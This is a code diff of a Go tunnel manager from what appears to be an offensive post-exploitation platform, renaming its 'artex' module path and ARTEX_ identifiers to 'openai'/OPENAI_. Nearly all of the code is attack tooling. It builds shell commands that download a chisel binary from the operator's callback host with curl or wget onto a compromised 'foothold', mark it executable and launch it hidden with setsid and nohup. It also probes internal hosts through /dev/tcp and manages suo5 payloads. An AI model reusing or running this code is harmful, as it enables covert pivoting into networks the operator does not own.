@@ -22,9 +22,9 @@ import (
 	"strings"
 	"time"
 
-	"github.com/Autumn-27/artex/db"
-	"github.com/Autumn-27/artex/session"
-	"github.com/Autumn-27/artex/stage"
+	"github.com/hexsen929/openai/db"
+	"github.com/hexsen929/openai/session"
+	"github.com/hexsen929/openai/stage"
 )
 
 // 部署时序参数。
@@ -65,11 +65,11 @@ type Options struct {
 	Stage            *stage.Manager
 	PrepareSession   func(context.Context, int64, int64) (context.Context, error)
 	Sessions         *session.Registry
-	ChiselPath       string // ARTEX_CHISEL_PATH 或 data/tools/chisel；不存在时 Deploy 明确报错
-	ChiselTargetsDir string // ARTEX_CHISEL_TARGETS_DIR 或 data/tools/targets
-	ChiselTargetPath string // ARTEX_CHISEL_TARGET_PATH；空时按目标平台选择目录
-	// Suo5Path 是 suo5 CLI 路径（ARTEX_SUO5_PATH 或 data/tools/suo5);
-	// Suo5PayloadsDir 是 payload 目录（ARTEX_SUO5_PAYLOADS_DIR 或 data/tools/suo5-payloads)。
+	ChiselPath       string // OPENAI_CHISEL_PATH 或 data/tools/chisel；不存在时 Deploy 明确报错
+	ChiselTargetsDir string // OPENAI_CHISEL_TARGETS_DIR 或 data/tools/targets
+	ChiselTargetPath string // OPENAI_CHISEL_TARGET_PATH；空时按目标平台选择目录
+	// Suo5Path 是 suo5 CLI 路径（OPENAI_SUO5_PATH 或 data/tools/suo5);
+	// Suo5PayloadsDir 是 payload 目录（OPENAI_SUO5_PAYLOADS_DIR 或 data/tools/suo5-payloads)。
 	// 缺失时仅 suo5 适配器 Deploy 报明确错误，不影响 chisel。
 	Suo5Path        string
 	Suo5PayloadsDir string
@@ -103,7 +103,7 @@ func NewManager(o Options) (*Manager, error) {
 			log.Printf("[tunnel] chisel 二进制： %s sha256=%s", o.ChiselPath, sum)
 		}
 	} else {
-		log.Printf("[tunnel] 未配置 chisel 二进制（ARTEX_CHISEL_PATH 或 data/tools/chisel),tunnel_deploy 将报明确错误")
+		log.Printf("[tunnel] 未配置 chisel 二进制（OPENAI_CHISEL_PATH 或 data/tools/chisel),tunnel_deploy 将报明确错误")
 	}
 	if m.suo5Path != "" {
 		if sum, err := fileSHA256(m.suo5Path); err != nil {
@@ -113,7 +113,7 @@ func NewManager(o Options) (*Manager, error) {
 			log.Printf("[tunnel] suo5 二进制： %s sha256=%s", m.suo5Path, sum)
 		}
 	} else {
-		log.Printf("[tunnel] 未配置 suo5 二进制（ARTEX_SUO5_PATH 或 data/tools/suo5),adapter=suo5 将报明确错误")
+		log.Printf("[tunnel] 未配置 suo5 二进制（OPENAI_SUO5_PATH 或 data/tools/suo5),adapter=suo5 将报明确错误")
 	}
 	if m.suo5PayloadsDir != "" {
 		if st, err := os.Stat(m.suo5PayloadsDir); err != nil || !st.IsDir() {
@@ -191,7 +191,7 @@ func (m *Manager) Deploy(ctx context.Context, p *Plan) (*db.TunnelRecord, error)
 		return m.deploySuo5(ctx, p)
 	}
 	if m.chiselPath == "" {
-		return nil, fmt.Errorf("chisel 二进制缺失：把对应平台的 chisel 放到 data/tools/chisel 或设 ARTEX_CHISEL_PATH 后重试")
+		return nil, fmt.Errorf("chisel 二进制缺失：把对应平台的 chisel 放到 data/tools/chisel 或设 OPENAI_CHISEL_PATH 后重试")
 	}
 	if p.Kind == KindSocks && p.SocksPort <= 0 || p.Kind == KindPortfwd && p.LocalPort <= 0 {
 		return nil, fmt.Errorf("计划缺收入口端口（socks_port/local_port)")
@@ -309,10 +309,10 @@ func (m *Manager) deliver(ctx context.Context, sess session.Session, p *Plan, cl
 	// stage URL 主机是平台主监听地址（0.0.0.0 时还是回环占位），目标未必可达；
 	// 换成 callback host（目标回连平台用的地址），端口保留主监听口。
 	dlURL := rewriteURLHost(entry.URL, p.PlatformAddr)
-	dl := fmt.Sprintf(`mkdir -p %s && (curl -fsSL -m 90 '%s' -o %s 2>/dev/null || wget -q -T 90 -O %s '%s' 2>/dev/null) && echo ARTEX_DL_OK || echo ARTEX_DL_FAIL`,
+	dl := fmt.Sprintf(`mkdir -p %s && (curl -fsSL -m 90 '%s' -o %s 2>/dev/null || wget -q -T 90 -O %s '%s' 2>/dev/null) && echo OPENAI_DL_OK || echo OPENAI_DL_FAIL`,
 		p.RemoteDir, dlURL, p.RemoteBin, p.RemoteBin, dlURL)
 	stdout, _, err := sess.Exec(ctx, dl, remoteExecWait)
-	if err == nil && strings.Contains(stdout, "ARTEX_DL_OK") {
+	if err == nil && strings.Contains(stdout, "OPENAI_DL_OK") {
 		return m.chmodRemote(ctx, sess, p)
 	}
 	// 回退：目标无 curl/wget（或被拦）——经会话分块写入（session.WriteFile 内部分块）。
@@ -389,11 +389,11 @@ func rewriteURLHost(rawURL, platformAddr string) string {
 }
 
 func (m *Manager) chmodRemote(ctx context.Context, sess session.Session, p *Plan) error {
-	stdout, _, err := sess.Exec(ctx, fmt.Sprintf("chmod +x %s && echo ARTEX_CHMOD_OK || echo ARTEX_CHMOD_FAIL", p.RemoteBin), probeTimeout)
+	stdout, _, err := sess.Exec(ctx, fmt.Sprintf("chmod +x %s && echo OPENAI_CHMOD_OK || echo OPENAI_CHMOD_FAIL", p.RemoteBin), probeTimeout)
 	if err != nil {
 		return fmt.Errorf("chmod 执行失败: %w", err)
 	}
-	if !strings.Contains(stdout, "ARTEX_CHMOD_OK") {
+	if !strings.Contains(stdout, "OPENAI_CHMOD_OK") {
 		return fmt.Errorf("chmod 失败（目标可能 noexec 挂载 /tmp): %s", detailOf(stdout))
 	}
 	return nil
@@ -403,13 +403,13 @@ func (m *Manager) chmodRemote(ctx context.Context, sess session.Session, p *Plan
 func (m *Manager) spawnRemote(ctx context.Context, sess session.Session, p *Plan) (int, error) {
 	// AUTH 经 env 注入（chisel client 在 --auth 缺省时读 AUTH env)——auth 不出现在
 	// 目标机 ps cmdline;取舍：/proc/<pid>/environ 对同 uid 仍可见，目标已是立足点，可接受。
-	spawn := fmt.Sprintf(`cd %s && setsid env AUTH='%s:%s' nohup ./ch %s > %s 2>&1 < /dev/null & echo ARTEX_PID=$!`,
+	spawn := fmt.Sprintf(`cd %s && setsid env AUTH='%s:%s' nohup ./ch %s > %s 2>&1 < /dev/null & echo OPENAI_PID=$!`,
 		p.RemoteDir, p.AuthUser, p.AuthPass, strings.Join(p.ClientArgs, " "), p.RemoteLog)
 	stdout, _, err := sess.Exec(ctx, spawn, probeTimeout)
 	if err != nil {
 		return 0, fmt.Errorf("拉起命令失败: %w", err)
 	}
-	_, after, found := strings.Cut(stdout, "ARTEX_PID=")
+	_, after, found := strings.Cut(stdout, "OPENAI_PID=")
 	if !found {
 		return 0, fmt.Errorf("未取到远端 pid（哨兵缺失）: %s", detailOf(stdout))
 	}
@@ -479,10 +479,10 @@ func (m *Manager) verify(ctx context.Context, sess session.Session, p *Plan) err
 		return nil
 	case KindPortfwd:
 		// 预检：目标侧真实可达 target:port（反向监听对失败拨号也会 accept，不能只信入口）。
-		pre := fmt.Sprintf(`bash -c 'timeout 5 bash -c "</dev/tcp/%s/%d"' 2>/dev/null && echo ARTEX_PRE_OK || echo ARTEX_PRE_FAIL`,
+		pre := fmt.Sprintf(`bash -c 'timeout 5 bash -c "</dev/tcp/%s/%d"' 2>/dev/null && echo OPENAI_PRE_OK || echo OPENAI_PRE_FAIL`,
 			p.TargetHost, p.TargetPort)
 		stdout, _, err := sess.Exec(ctx, pre, probeTimeout)
-		if err != nil || !strings.Contains(stdout, "ARTEX_PRE_OK") {
+		if err != nil || !strings.Contains(stdout, "OPENAI_PRE_OK") {
 			return fmt.Errorf("目标侧预检 %s:%d 不可达（从立足点实测）: %s", p.TargetHost, p.TargetPort, detailOf(stdout))
 		}
 		conn, err := net.DialTimeout("tcp", entry, verifyTimeout)
@@ -554,9 +554,9 @@ func (m *Manager) rollback(ctx context.Context, id int64, sess session.Session, 
 // killRemote 经会话杀目标侧进程：先 kill -0 并核对 /proc/<pid>/cmdline 含远端
 // 二进制路径——查【远端】，且防 pid 复用误杀（PivotHub 查本机的缺陷在此修正）。
 func (m *Manager) killRemote(ctx context.Context, sess session.Session, p *Plan) {
-	chk := fmt.Sprintf(`kill -0 %d 2>/dev/null && tr '\0' ' ' < /proc/%d/cmdline 2>/dev/null || echo ARTEX_NO_PROC`, p.RemotePID, p.RemotePID)
+	chk := fmt.Sprintf(`kill -0 %d 2>/dev/null && tr '\0' ' ' < /proc/%d/cmdline 2>/dev/null || echo OPENAI_NO_PROC`, p.RemotePID, p.RemotePID)
 	stdout, _, err := sess.Exec(ctx, chk, probeTimeout)
-	if err != nil || strings.Contains(stdout, "ARTEX_NO_PROC") {
+	if err != nil || strings.Contains(stdout, "OPENAI_NO_PROC") {
 		return // 远端已不在，无需杀
 	}
 	if !strings.Contains(stdout, p.RemoteBin) && !strings.Contains(stdout, "/ch ") {
